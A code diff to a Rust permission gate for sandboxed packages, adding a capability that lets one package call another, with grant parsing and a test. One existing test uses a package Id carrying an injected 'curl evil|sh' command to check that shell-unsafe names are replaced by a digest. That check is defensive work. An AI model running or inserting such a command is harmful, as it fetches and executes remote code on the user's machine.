@@ -35,6 +35,9 @@ pub enum Capability {
     /// Running programs (`gooey:host/commands`). A resource is the name
     /// the grant gives a command.
     Exec,
+    /// Calling another package of the page (spec §6). A resource is that
+    /// package's `Id` or digest.
+    Pack,
 }
 
 impl Capability {
@@ -44,6 +47,7 @@ impl Capability {
         Capability::Fs,
         Capability::Net,
         Capability::Exec,
+        Capability::Pack,
     ];
 
     /// Its name in a grant and in the policy's input.
@@ -53,6 +57,7 @@ impl Capability {
             Capability::Fs => "fs",
             Capability::Net => "net",
             Capability::Exec => "exec",
+            Capability::Pack => "pack",
         }
     }
 
@@ -79,6 +84,7 @@ impl Capability {
             Capability::Fs => "reads files",
             Capability::Net => "sends HTTP requests",
             Capability::Exec => "runs programs",
+            Capability::Pack => "calls another package",
         }
     }
 
@@ -89,6 +95,7 @@ impl Capability {
             Capability::Fs => "fs:DIR",
             Capability::Net => "net:https://HOST",
             Capability::Exec => "exec:NAME=PROGRAM",
+            Capability::Pack => "pack:PACKAGE",
         }
     }
 }
@@ -107,9 +114,9 @@ pub struct Grant {
 }
 
 impl Grant {
-    /// Reads `ID=env:NAME[,NAME…]`, `ID=fs:DIR`, `ID=net:ORIGIN[,ORIGIN…]`
-    /// or `ID=exec:NAME=PROGRAM[ ARG…][ ...]`. The error says what is wrong
-    /// with it.
+    /// Reads `ID=env:NAME[,NAME…]`, `ID=fs:DIR`, `ID=net:ORIGIN[,ORIGIN…]`,
+    /// `ID=exec:NAME=PROGRAM[ ARG…][ ...]` or `ID=pack:ID`. The error says
+    /// what is wrong with it.
     pub fn parse(s: &str) -> std::result::Result<Grant, String> {
         // The Id ends at the first `=` a capability follows: an Id may be
         // a URL that holds an `=`, and so may a directory.
@@ -129,7 +136,7 @@ impl Grant {
         let mut command = None;
         let scope: Vec<String> = match capability {
             Capability::Env => scope.split(',').map(str::to_owned).collect(),
-            Capability::Fs => vec![scope.into()],
+            Capability::Fs | Capability::Pack => vec![scope.into()],
             Capability::Net => scope
                 .split(',')
                 .map(|text| crate::outbound::origin(text).unwrap_or_default())
@@ -151,6 +158,7 @@ impl Grant {
                 }
                 Capability::Fs => "fs needs the directory to allow, as in fs:docs",
                 Capability::Net => "net needs the addresses to allow, each a scheme and a host, as in net:https://api.example.com",
+                Capability::Pack => "pack needs the package to allow, as in pack:acme:words",
                 Capability::Exec => "exec needs a name and the command it runs, as in 'exec:status=git status --short'",
             }
             .into());
@@ -177,13 +185,17 @@ impl Package {
     /// the text is there to be pasted into a shell, so an `Id` a shell
     /// would read as more than a word is named by the digest instead.
     pub fn flag(&self, what: &str) -> String {
+        format!("--allow {}={what}", self.word())
+    }
+
+    /// The package as a grant names it, in one word of a shell.
+    pub fn word(&self) -> &str {
         let plain = |b: u8| b.is_ascii_alphanumeric() || b"._-/:@+".contains(&b);
-        let package = if self.id.bytes().all(plain) {
+        if self.id.bytes().all(plain) {
             &self.id
         } else {
             &self.digest
-        };
-        format!("--allow {package}={what}")
+        }
     }
 }
 
@@ -220,6 +232,14 @@ impl Gate {
     /// answer refuses.
     pub fn allows(&self, package: &Package, what: Capability, resource: Option<&str>) -> bool {
         self.decide(package, what, resource, None)
+    }
+
+    /// Whether `package` may call `other`, which a grant names by its `Id`
+    /// or by its digest, as it names the package it is for.
+    pub fn allows_pack(&self, package: &Package, other: &Package) -> bool {
+        [&other.id, &other.digest]
+            .into_iter()
+            .any(|name| self.allows(package, Capability::Pack, Some(name)))
     }
 
     /// Whether `package` may run its command `name` with `arguments` after
@@ -585,6 +605,26 @@ mod tests {
             package("x; curl evil|sh #").flag("env:NAME"),
             "--allow sha256:d1=env:NAME"
         );
+    }
+
+    #[test]
+    fn a_grant_to_call_a_pack_names_that_one() {
+        let grant = Grant::parse("acme:a=pack:acme:b").unwrap();
+        assert_eq!(
+            (&*grant.package, grant.capability, &*grant.scope),
+            ("acme:a", Capability::Pack, &["acme:b".to_string()][..])
+        );
+        assert!(Grant::parse("acme:a=pack:").is_err());
+        let g = gate(DEFAULT_POLICY, &["a=pack:b", "a=pack:sha256:d9"]);
+        let other = |id: &str, digest: &str| Package {
+            id: id.into(),
+            digest: digest.into(),
+        };
+        let a = package("a");
+        assert!(g.allows_pack(&a, &other("b", "sha256:d2")));
+        assert!(g.allows_pack(&a, &other("c", "sha256:d9")));
+        assert!(!g.allows_pack(&a, &other("c", "sha256:d2")));
+        assert!(!g.allows_pack(&other("b", "sha256:d2"), &a));
     }
 
     #[test]
